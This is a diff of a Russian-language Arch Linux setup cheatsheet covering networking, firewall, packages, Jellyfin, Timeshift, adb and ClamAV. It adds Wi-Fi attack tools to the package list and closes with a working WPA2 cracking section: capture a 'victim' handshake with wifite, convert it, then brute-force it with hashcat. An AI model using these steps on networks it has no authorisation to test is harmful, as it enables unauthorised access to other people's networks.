@@ -14,10 +14,8 @@ ip a
 
 nmtui
 
-nmap -sn 192.168.12.0/24
+nmap -sn IP_АДРЕС_ПОДСЕТИ/ИНДЕКС
 ```
-
-Описание:
 
 - `ip a`: вывод сетевых интерфейсов и IP-адресов.
 - `nmtui`: текстовый интерфейс для настройки NetworkManager.
@@ -30,20 +28,18 @@ iwctl
 
 device list
 
-station wlan0 scan
+station ИМЯ_АДАПТЕРА scan
 
-station wlan0 get-networks
+station ИМЯ_АДАПТЕРА get-networks
 
-station wlan0 connect имя_сети
+station ИМЯ_АДАПТЕРА connect ИМЯ_СЕТИ
 ```
-
-Функции:
 
 - `iwctl`: запуск консоли iwd для управления Wi-Fi.
 - `device list`: вывод названий адаптеров.
-- `station wlan0 scan`: сканирования сети.
-- `station wlan0 get-networks`: вывод всех Wi-Fi-сетей, которые отсканировал `scan`.
-- `station wlan0 connect имя_сети`: подключение к сети.
+- `scan`: сканирования сети.
+- `get-networks`: вывод всех Wi-Fi-сетей, которые отсканировал `scan`.
+- `connect ИМЯ_СЕТИ`: подключение к сети.
 
 Проверка работоспособности сети:
 
@@ -73,6 +69,8 @@ sudo sysctl -p /etc/sysctl.d/99-custom.conf
 ## Включение firewall
 
 ```bash
+sudo systemctl enable --now ufw.service
+
 sudo ufw default deny incoming
 
 sudo ufw default allow outgoing
@@ -104,7 +102,7 @@ yay
 ```
 
 - для установки пакетов используем флаг `-S`, к примеру так: `sudo pacman -S пакет`, также с yay: `yay -S пакет`.
-- флаг `-Rns` удаляет пакет вместе с неиспользуемыми конфигурациями и зависимостями.
+- для удаления пакетов используется флаг `-Rns`. `-n` запрещает сохранять резервные конфигурационные файлы, `-s` удаляет ненужные зависимости.
 
 Установка yay:
 
@@ -158,6 +156,8 @@ rm -rf yay
 - `upower`: для вывода информации о батарее ноутбука.
 - `winetricks mesa-utils lib32-nvidia-utils lib32-mesa-utils`: для запуска старых игр.
 - `bluetui bluez bluez-utils`: bluetooth.
+- `clamav`: антивирус, для проверки файлов.
+- `hashcat hcxdumptool hcxtools cowpatty reaver wifite`: для манипуляций с сетью.
 
 ## Шрифты
 
@@ -178,6 +178,8 @@ fc-match "JetBrainsMono Nerd Font" && fc-match "Symbols Nerd Font"
 
 gsettings set org.gnome.desktop.interface font-name "JetBrainsMono Nerd Font 11"
 ```
+
+## Фон Thunar
 
 Для чёрного фона Thunar:
 
@@ -281,11 +283,12 @@ nano ~/.config/brave-flags.conf
 - `password-store`: отключение использования системного хранилища паролей, gnome, kwallet.
 - `enable-features`: включает рисование рамок и кнопок управления окном браузером через Wayland.
 - `disable-gpu-driver-bug-workarounds`: отключает костыли, которые Chromium применяет для конкретных драйверов видеокарт, если знает, что в них есть баги.
+
 - также желательно выключить QUIC: brave://flags/#enable-quic
 
 ## Vesktop
 
-Редактируем конфигурационный файл:
+Если при запуске `Vesktop` серый экран:
 
 ```bash
 nano ~/.config/vesktop-flags.conf
@@ -297,8 +300,6 @@ nano ~/.config/vesktop-flags.conf
 --enable-features=WaylandWindowDecorations
 --disable-gpu-driver-bug-workarounds
 ```
-
-- этот конфиг нужен, если при запуске `Vesktop` у вас просто серое окошко
 
 ## Jellyfin
 
@@ -317,13 +318,13 @@ sudo nano /etc/samba/smb.conf
    usershare allow guests = yes
 
 [Video]
-   path = /home/имя_пользователь/Videos
+   path = /home/ИМЯ_ПОЛЬЗОВАТЕЛЯ/Videos
    read only = yes
    guest ok = yes
-   force user = имя_пользователь
+   force user = ИМЯ_ПОЛЬЗОВАТЕЛЯ
 ```
 
-Добавление Samba в автозапуск и перезапуск docker:
+Добавление Samba в автозапуск и перезапускаем docker:
 
 ```bash
 sudo systemctl enable --now smb.service nmb.service
@@ -345,9 +346,9 @@ services:
     network_mode: host
     restart: unless-stopped
     volumes:
-      - /home/имя_пользователь/jellyfin/config:/config
-      - /home/имя_пользователь/jellyfin/cache:/cache
-      - /home/имя_пользователь/Videos:/media:ro
+      - $HOME/jellyfin/config:/config
+      - $HOME/jellyfin/cache:/cache
+      - $HOME/Videos:/media:ro
     environment:
       - NVIDIA_VISIBLE_DEVICES=all
       - NVIDIA_DRIVER_CAPABILITIES=all
@@ -377,10 +378,10 @@ docker compose up -d
 - `Enable Tone mapping`: +
 - `Encoding preset`: superfast
 - `Throttle Transcoding`: +
-- Если видео выводит мало fps: лимит битрейта во время просмотра видео поставить 15 Мбит/с
 
-Примечание:
+Примечания:
 
+- если видео выводит мало кадров, установите значение `Лимит битрейта` — 15 Мбит/с
 - если в системе установлен пакет `ufw` с параметром `deny incoming`, то нужно открыть порт 8096 `sudo ufw allow 8096/tcp`.
 
 ## CUPS
@@ -391,63 +392,9 @@ sudo systemctl enable --now cups
 yay -S cnrdrvcups-lb-bin
 ```
 
-- настройка: http://localhost:631 Администрирование - Добавить принтер.
-
-
-## Upower
-
-Вывод информации о батарее ноутбука:
-
-```bash
-upower -i $(upower -e | grep BAT)
-
-upower -d
-```
-
-## Ventoy, udisks2, udiskie, smartmontools
-
-```bash
-lsblk
-
-sudo smartctl -a /dev/nvme0n1
-
-sudo umount /dev/sdb
-
-sudo ventoy -i /dev/sdb
-```
-
-- `lsblk`: список всех дисков, видимых системе.
-- `smartctl -a`: вывод информации о конкретном диске.
-- `umount`: размонтировать диск.
-- `ventoy -i`: установить Ventoy на диск. ВНИМАНИЕ: Стирает все данные на накопителе!
-
-## Paccache
-
-```bash
-sudo paccache -rk0
-```
-
-- `-rk0 -rk2 -rk3`: флаг `-rk3` оставляет 3 пакета, `-rk2` оставляет 2 пакета `-rk0` удаляет все пакеты.
-- не рекомендуется постоянно использовать `-rk0`, так как исчезает возможность отката пакетов..
-
-## Netcat
-
-Пример для работы между двумя компьютерами:
-
-ПК1:
-
-```bash
-nc -l -p 9999
-```
-
-ПК2:
-
-```bash
-nc 192.168.1.15 9999
-```
-
-- `-l -p`: флаги включающие прослушивание на порту первого компьютера, обычно для netcat это 9999 порт.
-- `nc айпи порт`: подключение к слушающему узлу, чтобы узнать айпи первого компьютера пропишите `ip a`.
+Настройка: 
+1. Открываем веб интерфейс http://localhost:631 
+2. Переходим во вкладки Администрирование - Добавить принтер.
 
 ## Throne
 
@@ -467,24 +414,30 @@ sudo chmod u+s /opt/Throne/ThroneCore
 - `Прокси`:
 
 ```ini
-domain:ntc.rkn.quest
-suffix:jsdelivr.net
+domain:grok.com
+domain:x.ai
 suffix:wallhere.com
-ruleset:geosite-discord
-ruleset:geosite-youtube
+ruleset:geoip-cloudflare
+ruleset:geosite-facebook
+ruleset:geosite-fandom
+ruleset:geosite-github
 ruleset:geosite-google-gemini
+ruleset:geosite-instagram
+ruleset:geosite-intel
 ruleset:geosite-openai
+ruleset:geosite-rutracker
 ruleset:geosite-telegram
 ruleset:geosite-twitter
-ruleset:geosite-instagram
 ruleset:geosite-whatsapp
-ruleset:geosite-intel
-ruleset:geosite-rutracker
-ruleset:geosite-github
+ruleset:geosite-youtube
+processPath:/opt/vesktop/vesktop
 ```
 
-- в `Прокси` привёл примеры доменов.
-- таким образом прокси клиент будет прогонять через себя данные домены, а остальные будет отправлять мимо.
+- в `Прокси` привёл примеры правил.
+
+```text
+Таким образом, маршрутизация трафика, этих правил, будет проходить через сервер, а всё остальное по умолчанию, к примеру через домашний маршрутизатор.
+```
 
 В настройках маршрутизации, заходим в DNS и там выставляем данные параметры:
 
@@ -493,20 +446,6 @@ ruleset:geosite-github
 - `DNS сервер по умолчанию`: direct
 - `Cache Capacity`: 65536
 - `Включить DNS-маршрутизацию`: ✓
-
-## Android tools
-
-```bash
-adb shell pm list packages
-
-adb shell pm uninstall --user 0 `пакет`
-
-adb install name.apk
-```
-
-- `list packages`: список всех установленных пакетов.
-- `uninstall`: удаление пакета.
-- `install`: установка APK. Предварительно нужно перейти в директорию где он находится.
 
 ## Timeshift
 
@@ -520,7 +459,7 @@ sudo nano /etc/timeshift/timeshift.json
 
 ```ini
   "exclude" : [
-    " + /home/nullevasion/**",
+    " + /home/ИМЯ_ПОЛЬЗОВАТЕЛЯ/**",
     "+ /root/**"
   ],
 ```
@@ -531,6 +470,24 @@ sudo nano /etc/timeshift/timeshift.json
 sudo timeshift --create --comments "Full backup with home"
 ```
 
+Восстановление снимков:
+
+```bash
+mount /dev/ИМЯ_ДИСКА /mnt/boot
+
+sudo timeshift --restore
+```
+
+- имя диска можно узнать командой `lsblk`
+
+## Bluetooth
+
+Автозапуск `Bluetooth`:
+
+```bash
+sudo systemctl enable --now bluetooth.service
+```
+
 ---
 
 # Прочее
@@ -538,17 +495,17 @@ sudo timeshift --create --comments "Full backup with home"
 ## Поиск файлов
 
 ```bash
-sudo find / \( -iname "имя" -o -iname "ещё_имя.*" \) 2>/dev/null
+sudo find / \( -iname "ИМЯ" -o -iname "ИМЯ2.*" \) 2>/dev/null
 ```
 
-- в `ещё_имя.*` символ `*` говорит системе искать файлы с любыми символами после `.`, к примеру `photo.jpg` и `photo.jpeg`
+- в `ИМЯ2.*` символ `*` говорит системе искать файлы с любыми символами после `.`, к примеру `photo.jpg` и `photo.jpeg`.
 
 ## Wpctl
 
 ```bash
 wpctl status
 
-wpctl set-default номер
+wpctl set-default НОМЕР
 ```
 
 - `status`: вывод списка аудио и видео, `*` - дефолт.
@@ -557,6 +514,7 @@ wpctl set-default номер
 ## Oblivion Lost Remake 3.0
 
 Узнаём Wine Prefix ID игры:
+
 ```bash
 protontricks -l
 ```
@@ -581,19 +539,11 @@ PULSE_LATENCY_MSEC=60 WINEDLLOVERRIDES="openal32=n,b;dsound=n,b" %command% -ltx 
 Восстановление снимков с LUKS-контейнера:
 
 ```bash
-cryptsetup open /dev/nvme0n1p2 cryptroot
+cryptsetup open /dev/ИМЯ_РАЗДЕЛА cryptroot
 
 mount /dev/mapper/cryptroot /mnt
 
 sudo timeshift --snapshot-device /dev/mapper/cryptroot --restore
-```
-
-Восстановление снимков обычной системы:
-
-```bash
-mount /dev/nvme0n1p1 /mnt/boot
-
-sudo timeshift --restore
 ```
 
 ## Документы
@@ -604,7 +554,7 @@ sudo timeshift --restore
 qpdf documents.pdf --pages . 4-8 -- diplom.pdf
 ```
 
-- извлекает страницы с 4 по 8 из `documents.pdf` и сохраняет как `diplom.pdf`
+- извлекает страницы с 4 по 8 из `documents.pdf` и сохраняет как `diplom.pdf`.
 
 Для сжатия файла:
 
@@ -612,14 +562,7 @@ qpdf documents.pdf --pages . 4-8 -- diplom.pdf
 gs -sDEVICE=pdfwrite -dCompatibilityLevel=1.4 -dPDFSETTINGS=/ebook -dNOPAUSE -dQUIET -dBATCH -sOutputFile=compressed_part-1.pdf part-1.pdf
 ```
 
-- сжимает `part-1.pdf` с оптимальным качеством и сохраняет как `compressed_part-1.pdf`
-
-## Bluetooth
-
-```bash
-sudo systemctl enable --now bluetooth.service
-```
-- автозапуск `Bluetooth`.
+- сжимает `part-1.pdf` с оптимальным качеством и сохраняет как `compressed_part-1.pdf`.
 
 ## Timedatectl
 
@@ -628,10 +571,154 @@ sudo systemctl enable --now bluetooth.service
 ```bash
 timedatectl list-timezones
 
-sudo timedatectl set-timezone Eurone/Moscow
+sudo timedatectl set-timezone Europe/Moscow
 ```
 
 - `list-timezones`: список доступных временных зон.
 - `set-timezone`: установка нужной временной зоны.
+
+## Android tools
+
+```bash
+adb shell pm list packages
+
+adb shell pm uninstall --user 0 ИМЯ_ПАКЕТА
+
+adb shell cmd package install-existing --user 0 ИМЯ_ПАКЕТА
+
+adb install ИМЯ.apk
+
+```
+
+- `list packages`: список всех установленных пакетов.
+- `uninstall`: удаление пакета.
+- `install-existing`: возврат удалённого пакета.
+- `install`: установка APK. Предварительно нужно перейти в директорию где он находится.
+
+### Как вытащить APK приложения с Google Play
+
+Вытаскиваем APK:
+
+```bash
+PKG="ИМЯ_ПАКЕТА"
+DEST="$HOME/android-audit/$PKG"
+
+mkdir -p "$DEST"
+
+adb shell pm path "$PKG" \
+  | tr -d '\r' \
+  | sed 's/^package://' \
+  | while IFS= read -r path; do
+      [ -n "$path" ] && adb pull "$path" "$DEST/"
+    done
+```
+
+Переходим в директорию где лежит APK:
+
+```bash
+cd "$DEST"
+```
+
+Если приложение состоит из нескольких APK:
+
+```bash
+adb install-multiple -r ./*.apk
+```
+
+Если у вас только один универсальный base.apk:
+
+```bash
+adb install -r base.apk
+```
+
+- флаг `-r` устанавливает APK с заменой старого.
+
+## Upower
+
+Вывод информации о батарее ноутбука:
+
+```bash
+upower -i $(upower -e | grep BAT)
+
+upower -d
+```
+
+## Ventoy, udisks2, udiskie, smartmontools
+
+```bash
+lsblk
+
+sudo smartctl -a /dev/ИМЯ_ДИСКА
+
+sudo umount /dev/ИМЯ_ДИСКА
+
+sudo ventoy -i /dev/ИМЯ_ДИСКА
+```
+
+- `lsblk`: список всех дисков и их разделов, видимых системе, к примеру `sda`.
+- `smartctl -a`: вывод информации о конкретном диске.
+- `umount`: размонтировать диск.
+- `ventoy -i`: установить Ventoy на диск. ВНИМАНИЕ: Стирает все данные на накопителе!
+
+## Netcat
+
+Пример для работы между двумя компьютерами:
+
+ПК1:
+
+```bash
+nc -l -p 9999
+```
+
+ПК2:
+
+```bash
+nc IP_АДРЕС_ПК1 9999
+```
+
+- `-l -p`: флаги включающие прослушивание на порту первого компьютера, обычно для netcat это 9999 порт.
+- `nc IP_АДРЕС_ПК1`: подключение к слушающему узлу, чтобы узнать `IP_АДРЕС_ПК1` пропишите `ip a`.
+
+## ClamAV
+
+Обновление базы сигнатур:
+
+```bash
+sudo freshclam
+```
+
+Проверка диска на вирусы:
+
+```bash
+clamscan --recursive --infected --log="$HOME/clamav-transcend.log" '/run/media/ИМЯ_ПОЛЬЗОВАТЕЛЯ/Transcend'
+```
+
+Безопасное монтирование раздела, для просмотра:
+
+```bash
+udisksctl mount -b /dev/ИМЯ_РАЗДЕЛА --options ro,noexec,nodev,nosuid
+```
+
+## Взлом пароля WiFi-сети, с перехваченного handshake на WPA-2
+
+Запускаем `wifite`, выбираем жертву и ждём пока будет перехвачено подключение, для последующего взлома пароля.
+
+Далее переходим в директорию с `handshake`:
+
+```bash
+cd $HOME/hs
+```
+
+Конвертируем handshake (один раз):
+
+```bash
+hcxpcapngtool -o hash.hc22000 handshake_....cap
+```
+
+Запускаем перебор пароля для всех возможных комбинаций цифр от 0 до 9, длинной в 8 символов:
+
+```bash
+hashcat -m 22000 hash.hc22000 -a 3 '?d?d?d?d?d?d?d?d' -w 3
+```
 
 ---
